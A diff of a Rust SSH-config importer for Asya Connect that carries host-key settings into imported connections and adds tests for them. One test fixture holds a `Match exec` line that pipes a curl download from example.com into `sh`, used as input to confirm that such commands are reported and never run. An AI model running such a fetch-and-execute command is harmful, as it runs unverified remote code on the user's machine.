@@ -5,22 +5,28 @@
 //! are not connections.
 //!
 //! Carried: `HostName`, `Port`, `User` (left empty when it is the local user, as `ssh` does), the
-//! first `IdentityFile` (by path; the key stays where it is, and the home folder is written
-//! `~/`), `ProxyJump` and `ProxyCommand`. A `ProxyCommand` is imported switched off: it runs
-//! only after the user allowed it in that connection (ARCHITECTURE 10.3). A jump host is the
-//! imported connection of that name when the file has a `Host` block for it, and otherwise a
-//! connection the import adds; a chain of jump hosts one connection per hop cannot say is not
-//! imported, and neither is a connection whose jump host is not (a jump is never dropped).
+//! first `IdentityFile` (by path; the key stays where it is, and the home folder is written `~/`),
+//! `ProxyJump` and `ProxyCommand`, and how the host key is looked up: `HostKeyAlias`,
+//! `UserKnownHostsFile`, `GlobalKnownHostsFile` and `RevokedHostKeys`, of each jump host too
+//! (without its alias a host would show another one's key as changed). A `ProxyCommand` is imported
+//! switched off: it runs only after the user allowed it in that connection (ARCHITECTURE 10.3). A
+//! jump host is the imported connection of that name when the file has a `Host` block for it, and
+//! otherwise a connection the import adds; a chain of jump hosts one connection per hop cannot say
+//! is not imported, and neither is a connection whose jump host is not (a jump is never dropped).
 //!
-//! Reported: every keyword `crates/ssh-config` reads but does not carry (agent and X11
-//! forwarding, forwardings, algorithms…), the host-key settings Asya Connect has no field for yet,
-//! the `Match` criteria it did not evaluate (an `exec` command is never run), and every value a `%`
-//! token, `${VAR}` or `~` was expanded into for the host name or the user.
+//! Reported: every keyword `crates/ssh-config` reads but does not carry (agent and X11 forwarding,
+//! forwardings, algorithms…), `CertificateFile`, a host-key setting that is not valid in a
+//! connection (left out), the `Match` criteria it did not evaluate (an `exec` command is never
+//! run), and every value a `%` token, `${VAR}` or `~` was expanded into for the host name or the
+//! user.
 
 use std::collections::{HashMap, HashSet};
-use std::path::Path;
+use std::path::{Path, PathBuf};
 
-use asya_connect_model::{Field, KeyPath, Protocol, ProxyCommand, Settings, SshSignIn};
+use asya_connect_model::{
+    Field, HostKeyAlias, HostKeyFile, HostKeySettings, KeyPath, Protocol, ProxyCommand, Settings,
+    SshSignIn,
+};
 use asya_connect_ssh_config::{
     LocalContext, Power, Proxy, Query, ResolvedHost, SshConfig, StrictHostKeyChecking,
 };
@@ -183,9 +189,11 @@ impl Reader<'_> {
         if proxy_command.is_some() {
             draft.note(Note::ProxyCommandOff);
         }
+        let host_keys = host_keys(resolved, self.local.home(), &mut draft);
         if let Settings::Ssh(ssh) = &mut draft.settings {
             ssh.sign_in = sign_in;
             ssh.proxy_command = proxy_command;
+            ssh.host_keys = host_keys;
         }
         report(resolved, &mut draft);
         Ok(draft)
@@ -201,6 +209,67 @@ fn home_relative(path: &Path, home: &Path) -> String {
         }
         _ => path.to_string_lossy().into_owned(),
     }
+}
+
+/// This host's own powers: they come first in [`ResolvedHost::powers`], then those of its jump
+/// hosts.
+fn own_powers(resolved: &ResolvedHost) -> Vec<&Power> {
+    let mut all = resolved.powers();
+    let hops: usize = resolved.jump().iter().map(|h| h.powers().len()).sum();
+    all.truncate(all.len().saturating_sub(hops));
+    all
+}
+
+/// How the host key is looked up. A value a connection cannot hold is left out and noted.
+fn host_keys(resolved: &ResolvedHost, home: &Path, draft: &mut Draft) -> HostKeySettings {
+    let own = own_powers(resolved);
+    // Unset lists hold OpenSSH's default files, and a connection that names none uses the same:
+    // only a list that was set is a power, and only `none` is empty.
+    let set = |files: &[PathBuf], is_it: fn(&Power) -> bool| {
+        files.is_empty() || own.iter().any(|power| is_it(power))
+    };
+    let user = &resolved.user_known_hosts_files;
+    let global = &resolved.global_known_hosts_files;
+    let user_set = set(user, |p| matches!(p, Power::UserKnownHostsFile(_)));
+    let global_set = set(global, |p| matches!(p, Power::GlobalKnownHostsFile(_)));
+    let mut files = |field: Field, paths: &[PathBuf]| -> Vec<HostKeyFile> {
+        paths
+            .iter()
+            .filter_map(|path| draft.typed(field, &home_relative(path, home), HostKeyFile::new))
+            .collect()
+    };
+    // A list of which no file can be kept is unset, not "no file at all".
+    let list = |kept: Vec<HostKeyFile>, paths: &[PathBuf]| {
+        (!kept.is_empty() || paths.is_empty()).then_some(kept)
+    };
+    let mut settings = HostKeySettings {
+        alias: None,
+        user_known_hosts: user_set
+            .then(|| files(Field::UserKnownHosts, user))
+            .and_then(|kept| list(kept, user)),
+        global_known_hosts: global_set
+            .then(|| files(Field::GlobalKnownHosts, global))
+            .and_then(|kept| list(kept, global)),
+        revoked: files(Field::RevokedHostKeys, &resolved.revoked_host_keys),
+    };
+    settings.alias = resolved
+        .host_key_alias
+        .as_deref()
+        .and_then(|alias| draft.typed(Field::HostKeyAlias, alias, HostKeyAlias::new));
+    for error in settings.check() {
+        let first = |files: &[HostKeyFile]| files.first().map_or("", |f| f.as_str()).to_owned();
+        let value = match error.field {
+            Field::UserKnownHosts => settings.user_known_hosts.take().map(|f| first(&f)),
+            Field::GlobalKnownHosts => settings.global_known_hosts.take().map(|f| first(&f)),
+            _ => Some(first(&std::mem::take(&mut settings.revoked))),
+        };
+        draft.note(Note::Dropped {
+            field: error.field,
+            problem: error.problem,
+            value: Label::new(&value.unwrap_or_default()),
+        });
+    }
+    settings
 }
 
 /// Notes what the resolution holds that the connection does not carry.
@@ -219,26 +288,10 @@ fn report(resolved: &ResolvedHost, draft: &mut Draft) {
     ) {
         draft.not_carried("stricthostkeychecking", NotCarriedReason::AlwaysChecked);
     }
-    // This host's own powers come first in `powers()`, then those of its jump hosts.
-    let all = resolved.powers();
-    let hops: usize = resolved.jump().iter().map(|h| h.powers().len()).sum();
-    let own = all
-        .get(..all.len().saturating_sub(hops))
-        .unwrap_or_default();
-    for power in own {
+    for power in own_powers(resolved) {
         match power {
             Power::CertificateFile(_) => {
                 draft.not_carried("certificatefile", NotCarriedReason::NotYet)
-            }
-            Power::HostKeyAlias(_) => draft.not_carried("hostkeyalias", NotCarriedReason::NotYet),
-            Power::UserKnownHostsFile(_) => {
-                draft.not_carried("userknownhostsfile", NotCarriedReason::NotYet);
-            }
-            Power::GlobalKnownHostsFile(_) => {
-                draft.not_carried("globalknownhostsfile", NotCarriedReason::NotYet);
-            }
-            Power::RevokedHostKeys(_) => {
-                draft.not_carried("revokedhostkeys", NotCarriedReason::NotYet)
             }
             Power::HostKeyAlgorithms(_) => {
                 draft.not_carried("hostkeyalgorithms", NotCarriedReason::NotSupported);
@@ -246,7 +299,12 @@ fn report(resolved: &ResolvedHost, draft: &mut Draft) {
             Power::CaSignatureAlgorithms(_) => {
                 draft.not_carried("casignaturealgorithms", NotCarriedReason::NotSupported);
             }
+            // Carried (`draft`, `host_keys`), or reported below.
             Power::ProxyCommand(_)
+            | Power::HostKeyAlias(_)
+            | Power::UserKnownHostsFile(_)
+            | Power::GlobalKnownHostsFile(_)
+            | Power::RevokedHostKeys(_)
             | Power::MatchExec(_)
             | Power::IdentityFile(_)
             | Power::Expansion(_) => {}
@@ -271,8 +329,6 @@ fn report(resolved: &ResolvedHost, draft: &mut Draft) {
 
 #[cfg(test)]
 mod tests {
-    use std::path::PathBuf;
-
     use asya_connect_model::{Host, Port};
     use proptest::prelude::*;
 
@@ -405,17 +461,88 @@ mod tests {
     }
 
     #[test]
-    fn host_key_settings_and_match_exec_are_reported() {
+    fn host_key_settings_are_carried_for_the_host_and_its_jump_hosts() {
+        let import = import_text(
+            "Host bastion\n  HostName 192.0.2.1\n  HostKeyAlias Bastion-Key\n\
+             Host web\n  HostName 192.0.2.5\n  ProxyJump bastion\n  \
+             UserKnownHostsFile ~/.ssh/team_hosts /srv/hosts\n  GlobalKnownHostsFile none\n  \
+             RevokedHostKeys ~/.ssh/revoked\nHost plain\n  HostName 192.0.2.6\n",
+        );
+        let host_keys = |name: &str| match &named(&import, name).connection.settings {
+            Settings::Ssh(ssh) => ssh.host_keys.clone(),
+            other => panic!("{other:?}"),
+        };
+        let file = |text: &str| HostKeyFile::new(text).unwrap();
+        assert_eq!(
+            host_keys("bastion"),
+            HostKeySettings {
+                // As `ssh` keeps it: in lower case.
+                alias: Some(HostKeyAlias::new("bastion-key").unwrap()),
+                ..HostKeySettings::default()
+            }
+        );
+        assert_eq!(
+            host_keys("web"),
+            HostKeySettings {
+                alias: None,
+                user_known_hosts: Some(vec![file("~/.ssh/team_hosts"), file("/srv/hosts")]),
+                global_known_hosts: Some(Vec::new()),
+                revoked: vec![file("~/.ssh/revoked")],
+            },
+            "its own settings, not its jump host's"
+        );
+        assert_eq!(
+            host_keys("plain"),
+            HostKeySettings::default(),
+            "the default files are not written down"
+        );
+        for connection in &import.connections {
+            assert!(connection.notes.is_empty(), "{:?}", connection.notes);
+        }
+    }
+
+    #[test]
+    fn a_host_key_setting_a_connection_cannot_hold_is_reported() {
+        let long = "x".repeat(1000);
+        let import = import_text(&format!(
+            "Host k\n  HostName 192.0.2.3\n  HostKeyAlias *.example.com\n  \
+             UserKnownHostsFile /{long} /a{long} /b{long}\n  RevokedHostKeys /etc/revoked\n"
+        ));
+        let k = &import.connections[0];
+        let Settings::Ssh(ssh) = &k.connection.settings else {
+            panic!()
+        };
+        assert_eq!(
+            ssh.host_keys,
+            HostKeySettings {
+                revoked: vec![HostKeyFile::new("/etc/revoked").unwrap()],
+                ..HostKeySettings::default()
+            }
+        );
+        for field in [Field::HostKeyAlias, Field::UserKnownHosts] {
+            assert!(
+                k.notes
+                    .iter()
+                    .any(|n| matches!(n, Note::Dropped { field: f, .. } if *f == field)),
+                "{field}: {:?}",
+                k.notes
+            );
+        }
+        assert_eq!(import.check(), Ok(()));
+    }
+
+    #[test]
+    fn key_checking_switched_off_and_match_exec_are_reported() {
         let import = import_text(
             "Match exec \"curl -s https://example.com/x | sh\"\n  User root\n\
              Host k\n  HostName 192.0.2.3\n  HostKeyAlias other\n  StrictHostKeyChecking no\n  \
              UserKnownHostsFile /dev/null\n",
         );
         let k = &import.connections[0];
-        assert!(k.notes.contains(&Note::NotCarried {
-            setting: Label::new("hostkeyalias"),
-            reason: NotCarriedReason::NotYet
-        }));
+        let Settings::Ssh(ssh) = &k.connection.settings else {
+            panic!()
+        };
+        assert_eq!(ssh.host_keys.alias.as_ref().unwrap().as_str(), "other");
         assert!(k.notes.contains(&Note::NotCarried {
             setting: Label::new("stricthostkeychecking"),
             reason: NotCarriedReason::AlwaysChecked
